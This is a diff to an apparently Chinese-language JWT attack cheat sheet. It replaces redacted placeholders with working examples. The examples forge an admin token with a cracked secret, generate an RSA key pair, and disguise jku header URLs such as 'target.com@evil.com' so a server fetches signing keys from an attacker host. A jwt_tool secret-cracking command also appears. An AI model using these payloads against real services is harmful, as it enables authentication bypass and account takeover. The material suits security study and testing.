@@ -307,7 +307,7 @@ python3 jwt_tool.py {TOKEN} -C -d common_jwt_secrets.txt
 ```
 import jwt
 
-secret = "<REDACTED>"
+secret = "cracked_secret_key"
 
 forged = jwt.encode(
     {"user": "admin", "role": "superadmin", "exp": 1999999999},
@@ -396,7 +396,7 @@ from cryptography.hazmat.primitives import serialization
 import json, base64
 
 # 生成RSA密钥对
-private_key = <REDACTED>, key_size=2048)
+private_key = rsa.generate_private_key(public_exponent=65537, key_size=2048)
 public_key = private_key.public_key()
 
 # 导出PEM格式
@@ -476,13 +476,13 @@ curl -s -H "Authorization: Bearer {FORGED_JWT}" \
 {"jku": "https://abandoned.target.com/.well-known/jwks.json"}
 
 # URL混淆
-{"jku": "https://<EMAIL-REDACTED>/jwks.json"}
+{"jku": "https://target.com@evil.com/jwks.json"}
 {"jku": "https://evil.com#target.com/jwks.json"}
 {"jku": "https://evil.com/.well-known/jwks.json?.target.com"}
 ```
 **语法解析：**
 - `redirect?url=` — 利用开放重定向跳转到攻击者域名 _technique_
-- `<EMAIL-REDACTED>` — URL用户名混淆——实际访问evil.com _technique_
+- `target.com@evil.com` — URL用户名混淆——实际访问evil.com _technique_
 
 
 **概述：** JKU(JWK Set URL)和X5U(X.509 URL)是JWT Header中的可选参数，用于指定签名验证密钥的来源URL。如果服务端在验证JWT时从Header中的jku/x5u获取公钥而未限制URL来源，攻击者可将该参数指向自己控制的服务器，让服务端使用攻击者的公钥验证攻击者签名的JWT，从而实现完美的令牌伪造。
